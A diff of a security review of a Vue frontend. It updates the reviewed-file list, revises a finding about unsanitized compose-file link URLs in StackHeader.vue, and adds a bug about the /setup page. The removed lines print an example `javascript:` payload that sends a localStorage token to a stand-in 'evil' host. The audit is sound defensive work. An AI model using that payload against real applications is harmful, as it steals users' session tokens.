@@ -1,11 +1,16 @@
 # 19 — Frontend (Vue)
 
 **Files reviewed:** `frontend/src/mixins/socket.ts`, `frontend/src/router.ts`,
-`frontend/src/sso-handoff.ts`, `frontend/src/components/stack/StackHeader.vue`,
+`frontend/src/sso-handoff.ts` (removed since), `frontend/src/components/stack/StackHeader.vue`,
 `StackServices.vue`, `frontend/src/pages/ImageDetail.vue`, `frontend/src/components/images/images.ts`,
 `frontend/src/components/signatures/signatures.ts`, `frontend/src/components/templates/TemplateDialog.vue`,
 `frontend/src/components/git/*`, `frontend/src/components/Terminal.vue`, plus a sweep of all
 `:href` bindings and raw-HTML sinks.
+
+Added in the check of 2026-12-22: `Login.vue`, `Setup.vue`, `HostsCard.vue`, `Users.vue`, `Account.vue`,
+`Jobs.vue`, `EnforcementDialog.vue`, `VolumeFiles.vue`, `tasks.ts` and parts of `Compose.vue`, `Networks.vue`, `Volumes.vue`
+and `VolumeBackups.vue`. The other components were only searched for raw HTML, `eval`, link targets and
+`localStorage`, not read one by one.
 
 Done well: there is **no `v-html`, `innerHTML`, `insertAdjacentHTML` or `document.write`**
 anywhere, so server data (logs, compose files, image labels, scan findings, catalog texts) is
@@ -64,14 +69,12 @@ accounts.
 
 `StackHeader.vue` turns every entry of `x-dockge.urls` from the compose file into
 `<a :href="item.url">`, without checking the scheme. Vue 3 does not sanitize `href`, so a stack
-can carry `javascript:fetch('//evil/?t='+localStorage.token)`. The compose file comes from
+can carry a `javascript:` URL. The compose file comes from
 editors, linked **Git repositories** (anyone with push access, not necessarily a Kontama user)
 and templates.
 
 Today the links have `target="_blank" rel="noopener"`, and modern browsers don't run a
-`javascript:` URL in a new noopener tab (the new tab has an opaque origin). So this is not
-exploitable as-is. But it is one refactor away from stored XSS (dropping `target`, or someone
-copying the pattern into a same-tab link). The other link sources were already filtered for
+`javascript:` URL in a new noopener tab (the new tab has an opaque origin). The Content-Security-Policy (19.4) blocks `javascript:` URLs too, and the session token is no longer readable by scripts (19.2). So this is not exploitable as-is. It is still worth closing, because a link can carry any other scheme. The other link sources were already filtered for
 this exact reason.
 
 **Fix:** filter with the existing `safeUrl()` (`/^https?:\/\//`) and show non-http entries as
@@ -100,3 +103,10 @@ stored token there (`loginByToken`). Setting the flag needs script access or a s
 already. But behind a reverse proxy, port 5001 on that hostname may be a *different* service, or
 another user's on shared hosting. A development switch shouldn't be reachable in production
 builds. Gate it on `import.meta.env.DEV` only.
+
+## 19.6 `/setup` doesn't redirect on an instance that is already set up — Low (bug)
+
+`Setup.vue:68` sends `needSetup` and waits for the answer, but no handler in the backend listens for that event. Opening
+`/setup` on a running instance shows the form for a first account; sending it only gives an error.
+
+**Fix:** answer the event (and add it to `PUBLIC_EVENTS`), or decide in the frontend from the `setup` event.
